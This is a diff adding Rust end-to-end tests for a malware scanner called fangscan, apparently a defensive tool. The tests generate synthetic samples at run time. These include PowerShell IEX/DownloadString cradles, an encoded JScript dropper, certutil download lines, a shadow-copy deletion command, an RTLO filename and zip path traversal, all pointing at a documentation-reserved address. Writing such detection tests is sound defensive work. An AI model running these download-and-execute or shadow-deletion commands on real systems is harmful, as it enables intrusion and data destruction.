@@ -1,0 +1,282 @@
+//! Reproducible end-to-end tests: every sample is built here, at test time, from code in this file, so a fresh
+//! clone can run them with no sample files and nothing is downloaded. They run the real fangscan binary.
+//!
+//! All samples are synthetic and harmless: nothing in them can run on its own, and every address is 203.0.113.7
+//! (reserved for documentation, RFC 5737). They only look like malware to the rules. No real malware is used.
+//!
+//! What they show: fangscan's verdicts on known-shaped inputs. What they don't: how well it detects real malware
+//! (that needs a measured corpus; see docs/TESTING.md).
+
+use std::collections::BTreeMap;
+use std::path::{Path, PathBuf};
+use std::process::Command;
+use std::{env, fs};
+
+struct Scan {
+    code: i32,
+    /// path (archives: the archive) -> (verdict, score, reason lines)
+    flagged: BTreeMap<String, (String, u32, Vec<String>)>,
+    /// paths listed as not fully checked, with why
+    unchecked: Vec<(String, String)>,
+    text: String,
+}
+
+fn scan(dir: &Path, sandbox: bool) -> Scan {
+    let home = dir.with_extension("home");
+    fs::create_dir_all(home.join("fangscan")).unwrap();
+    let mut command = Command::new(env!("CARGO_BIN_EXE_fangscan"));
+    command.arg(dir).env("LOCALAPPDATA", &home).env_remove("FANGSCAN_PASSWORD");
+    if !sandbox {
+        // No Java on the PATH: JavaScript gets static checks only.
+        command.env("PATH", "");
+    }
+    let out = command.output().expect("can't run fangscan");
+    let text = String::from_utf8_lossy(&out.stdout).into_owned();
+    let (mut flagged, mut unchecked) = (BTreeMap::new(), Vec::new());
+    let (mut current, mut listing): (Option<String>, Option<String>) = (None, None);
+    for line in text.lines() {
+        if let Some(verdict) = ["LIKELY MALWARE", "SUSPICIOUS"].into_iter().find(|v| line.starts_with(&format!("{v}  score "))) {
+            let (score, path) = line[verdict.len() + 8..].split_once("  ").unwrap();
+            let path = path.split(" > ").next().unwrap().to_string();
+            flagged.entry(path.clone()).or_insert((verdict.to_string(), score.parse().unwrap(), Vec::new()));
+            current = Some(path);
+        } else if let (Some(path), Some(reason)) = (&current, line.strip_prefix("    +")) {
+            flagged.get_mut(path).unwrap().2.push(reason.to_string());
+        } else if line.starts_with("NOT FULLY CHECKED") {
+            (current, listing) = (None, Some(String::new()));
+        } else if let (Some(at), Some(why)) = (&listing, line.strip_prefix("      - ")) {
+            unchecked.push((at.clone(), why.to_string()));
+        } else if listing.is_some() && line.starts_with("    ") {
+            listing = Some(line.trim().to_string());
+        } else if line.is_empty() {
+            current = None;
+        }
+    }
+    Scan { code: out.status.code().unwrap_or(-1), flagged, unchecked, text }
+}
+
+impl Scan {
+    fn verdict(&self, path: &Path) -> &str {
+        self.flagged.get(&path.display().to_string()).map_or("clean", |f| f.0.as_str())
+    }
+
+    fn reasons(&self, path: &Path) -> String {
+        self.flagged.get(&path.display().to_string()).map_or(String::new(), |f| f.2.join("\n"))
+    }
+
+    fn unchecked(&self, path: &Path) -> bool {
+        let p = path.display().to_string();
+        self.unchecked.iter().any(|(at, _)| at == &p || at.starts_with(&format!("{p} > ")))
+    }
+}
+
+fn fresh(test: &str) -> PathBuf {
+    let dir = env::temp_dir().join(format!("fangscan-synthetic-{test}-{}", std::process::id()));
+    let _ = fs::remove_dir_all(&dir);
+    fs::create_dir_all(&dir).unwrap();
+    dir
+}
+
+fn crc32(data: &[u8]) -> u32 {
+    let mut crc = !0u32;
+    for &b in data {
+        crc ^= u32::from(b);
+        for _ in 0..8 {
+            crc = if crc & 1 == 1 { (crc >> 1) ^ 0xEDB8_8320 } else { crc >> 1 };
+        }
+    }
+    !crc
+}
+
+/// A ZIP with stored (uncompressed) entries, written by hand so the test needs no tool.
+fn zip(entries: &[(&str, &[u8])]) -> Vec<u8> {
+    let (mut out, mut central) = (Vec::new(), Vec::new());
+    for (name, data) in entries {
+        let offset = out.len() as u32;
+        let header = |sig: u32, central: bool| {
+            let mut h = sig.to_le_bytes().to_vec();
+            if central {
+                h.extend(20u16.to_le_bytes());
+            }
+            h.extend(20u16.to_le_bytes()); // version needed
+            h.extend([0, 0, 0, 0, 0, 0, 0, 0]); // flags, method (stored), time, date
+            h.extend(crc32(data).to_le_bytes());
+            h.extend((data.len() as u32).to_le_bytes());
+            h.extend((data.len() as u32).to_le_bytes());
+            h.extend((name.len() as u16).to_le_bytes());
+            h.extend(0u16.to_le_bytes()); // extra
+            if central {
+                h.extend([0; 6]); // comment length, disk, internal attributes
+                h.extend(0u32.to_le_bytes()); // external attributes
+                h.extend(offset.to_le_bytes());
+            }
+            h.extend(name.as_bytes());
+            h
+        };
+        out.extend(header(0x0403_4b50, false));
+        out.extend(*data);
+        central.extend(header(0x0201_4b50, true));
+    }
+    let start = out.len() as u32;
+    out.extend(&central);
+    out.extend(0x0605_4b50u32.to_le_bytes());
+    out.extend([0, 0, 0, 0]);
+    out.extend((entries.len() as u16).to_le_bytes());
+    out.extend((entries.len() as u16).to_le_bytes());
+    out.extend((central.len() as u32).to_le_bytes());
+    out.extend(start.to_le_bytes());
+    out.extend(0u16.to_le_bytes());
+    out
+}
+
+/// The smallest thing Windows would call a program: "MZ", the PE offset at 0x3c, then "PE\0\0" there.
+fn pe(extra: &[u8]) -> Vec<u8> {
+    let mut pe = vec![0u8; 0x200];
+    pe[..2].copy_from_slice(b"MZ");
+    pe[0x3c] = 0x40;
+    pe[0x40..0x44].copy_from_slice(b"PE\0\0");
+    pe.extend_from_slice(extra);
+    pe
+}
+
+/// A JavaScript look-alike dropper whose only telling words appear after decoding char codes.
+fn dropper() -> String {
+    let codes: Vec<String> = "new ActiveXObject('WScript.Shell').Run('powershell -w hidden http://203.0.113.7/a')".bytes().map(|b| b.to_string()).collect();
+    format!("var c=[{}];eval(String.fromCharCode.apply(null,c));", codes.join(","))
+}
+
+#[test]
+fn benign_files_stay_clean() {
+    let dir = fresh("benign");
+    let files: &[(&str, &[u8])] = &[
+        ("notes.txt", b"Shopping: milk, eggs, bread.\n"),
+        ("cars.csv", b"MZ,make,model\n1,Mazda,MX-5\n"),
+        ("app.js", b"function add(a, b) { return a + b; }\nconsole.log(add(1, 2));\n"),
+        ("backup.ps1", b"Get-ChildItem C:\\Data | Copy-Item -Destination 'D:\\Backup'\n"),
+        ("photo.jpg", b"\xFF\xD8\xFF\xE0\x00\x10JFIF\x00"),
+        ("empty.bin", b""),
+        ("unknown.xyz", &[0x13, 0x37, 0, 1, 2, 3]),
+    ];
+    for (name, data) in files {
+        fs::write(dir.join(name), data).unwrap();
+    }
+    fs::write(dir.join("holiday.zip"), zip(&[("day1.txt", b"sunny"), ("day2.csv", b"a,b\n1,2\n")])).unwrap();
+    let scan = scan(&dir, true);
+    assert!(scan.flagged.is_empty(), "false alarms:\n{}", scan.text);
+    assert!(scan.unchecked.is_empty(), "everything here can be read:\n{}", scan.text);
+    assert_eq!(scan.code, 0, "{}", scan.text);
+}
+
+#[test]
+fn disguised_and_obfuscated_samples_are_flagged() {
+    let dir = fresh("suspicious");
+    let cases: Vec<(&str, Vec<u8>, &str, &str)> = vec![
+        ("invoice.pdf.js", dropper().into_bytes(), "LIKELY MALWARE", "double extension .pdf.js"),
+        ("photo.jpg", pe(b""), "LIKELY MALWARE", "program disguised as .jpg"),
+        ("report\u{202e}fdp.exe", pe(b""), "LIKELY MALWARE", "right-to-left override"),
+        ("update.ps1", b"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/a')\n".to_vec(), "LIKELY MALWARE", "PowerShell web download"),
+        ("joined.ps1", b"$a = 'Net.We'; $b = 'bClient'\n$c = New-Object ($a + $b)\n&('I'+'E'+'X') $c.DownloadString('http://203.0.113.7/j')\n".to_vec(), "LIKELY MALWARE", "[decoded]"),
+        ("run.vbs", b"Set s = CreateObject(\"WScript.Shell\")\ns.Run \"powershell -w hidden http://203.0.113.7/v\", 0\n".to_vec(), "LIKELY MALWARE", "runs shell commands"),
+        ("tool.bat", b"@echo off\r\npow^ers^hell -enc AAAA\r\ncertutil -urlcache -f http://203.0.113.7/x x.exe\r\n".to_vec(), "LIKELY MALWARE", "certutil"),
+        ("ransom.exe", pe(b"..vssadmin delete shadows /all /quiet.."), "LIKELY MALWARE", "deletes shadow copies"),
+    ];
+    for (name, data, _, _) in &cases {
+        fs::write(dir.join(name), data).unwrap();
+    }
+    let scan = scan(&dir, true);
+    for (name, _, verdict, reason) in &cases {
+        let path = dir.join(name);
+        assert_eq!(scan.verdict(&path), *verdict, "{name}:\n{}", scan.text);
+        assert!(scan.reasons(&path).contains(reason), "{name} should say {reason:?}:\n{}", scan.reasons(&path));
+    }
+    assert_eq!(scan.code, 1);
+}
+
+#[test]
+fn archive_edge_cases() {
+    let dir = fresh("archives");
+    let script = dropper();
+    // A script hidden two archives deep, a path that climbs out of its folder, and a nest deeper than fangscan opens.
+    let inner = zip(&[("invoice.js", script.as_bytes())]);
+    fs::write(dir.join("nested.zip"), zip(&[("docs.zip", &inner)])).unwrap();
+    fs::write(dir.join("climb.zip"), zip(&[("..\\..\\startup.vbs", b"CreateObject(\"WScript.Shell\").Run \"calc\"\n")])).unwrap();
+    let mut deep = zip(&[("a.txt", b"bottom")]);
+    for _ in 0..6 {
+        deep = zip(&[("next.zip", &deep)]);
+    }
+    fs::write(dir.join("deep.zip"), &deep).unwrap();
+    // Damaged and fake archives: they must be reported as not checked, never passed as clean.
+    let mut cut = zip(&[("a.js", script.as_bytes())]);
+    cut.truncate(cut.len() / 2);
+    fs::write(dir.join("cut.zip"), &cut).unwrap();
+    fs::write(dir.join("fake.7z"), b"7z\xBC\xAF\x27\x1C this is not a real 7z archive at all").unwrap();
+    fs::write(dir.join("noise.cab"), (0..4096u32).map(|i| (i.wrapping_mul(2_654_435_761) >> 13) as u8).collect::<Vec<u8>>()).unwrap();
+    // A header that claims a huge entry: no allocation of that size may happen.
+    let mut liar = zip(&[("big.exe", &pe(b""))]);
+    liar[18..26].copy_from_slice(&[0xFF; 8]);
+    fs::write(dir.join("liar.zip"), &liar).unwrap();
+
+    let scan = scan(&dir, true);
+    assert_eq!(scan.verdict(&dir.join("nested.zip")), "LIKELY MALWARE", "{}", scan.text);
+    assert!(scan.reasons(&dir.join("climb.zip")).contains("tries to unpack outside its folder"), "{}", scan.text);
+    assert!(scan.reasons(&dir.join("deep.zip")).contains("more archives inside each other"), "{}", scan.text);
+    for broken in ["cut.zip", "fake.7z", "noise.cab"] {
+        assert!(scan.unchecked(&dir.join(broken)) || scan.verdict(&dir.join(broken)) != "clean", "{broken} passed as clean:\n{}", scan.text);
+    }
+    assert_eq!(scan.code, 1, "{}", scan.text);
+}
+
+#[test]
+fn sandbox_attacks_are_contained_and_reported() {
+    let dir = fresh("attacks");
+    let marker = dir.join("escaped.txt");
+    let marker_js = marker.display().to_string().replace('\\', "\\\\");
+    fs::write(
+        dir.join("escape.js"),
+        format!(
+            "try {{ java.lang.Runtime.getRuntime().exec('cmd'); }} catch (e) {{}}\n\
+             try {{ Packages.java.io.File('{marker_js}').createNewFile(); }} catch (e) {{}}\n\
+             new ActiveXObject('Scripting.FileSystemObject').CreateTextFile('{marker_js}');\n\
+             new ActiveXObject('WScript.Shell').Run('cmd /c echo x > \"{marker_js}\"');\n\
+             while (true) {{}}\n"
+        ),
+    )
+    .unwrap();
+    let scan = scan(&dir, true);
+    assert!(!marker.exists(), "a sandboxed script wrote to the host");
+    let reasons = scan.reasons(&dir.join("escape.js"));
+    assert!(reasons.contains("[sandbox] runs shell commands"), "{}", scan.text);
+    assert!(reasons.contains("reached for Java, which the sandbox does not have (blocked)"), "{}", scan.text);
+}
+
+#[test]
+fn without_java_javascript_is_reported_as_not_fully_checked() {
+    let dir = fresh("nojava");
+    let script = dir.join("odd.js");
+    fs::write(&script, dropper()).unwrap();
+    let scan = scan(&dir, false);
+    // Statically it only shows light signs, so it is not flagged; but it must not pass as checked either.
+    if scan.verdict(&script) == "clean" {
+        assert!(scan.unchecked(&script), "{}", scan.text);
+        assert_eq!(scan.code, 3, "nothing flagged, not everything checked: {}", scan.text);
+    }
+}
+
+#[test]
+fn signatures_are_a_signal_not_a_pass() {
+    let dir = fresh("signed");
+    let notepad = Path::new(r"C:\Windows\System32\notepad.exe");
+    if !notepad.exists() {
+        return; // not Windows' usual layout: nothing to compare against
+    }
+    let copy = dir.join("notepad.exe");
+    fs::copy(notepad, &copy).unwrap();
+    let mut changed = fs::read(notepad).unwrap();
+    let middle = changed.len() / 2;
+    changed[middle] ^= 1;
+    fs::write(dir.join("changed.exe"), &changed).unwrap();
+    let scan = scan(&dir, false);
+    // A Windows program, out of its folder, is no longer in a catalog: it is unsigned, which alone is not enough.
+    assert_eq!(scan.verdict(&copy), "clean", "{}", scan.text);
+    assert_eq!(scan.verdict(&dir.join("changed.exe")), "clean", "{}", scan.text);
+}
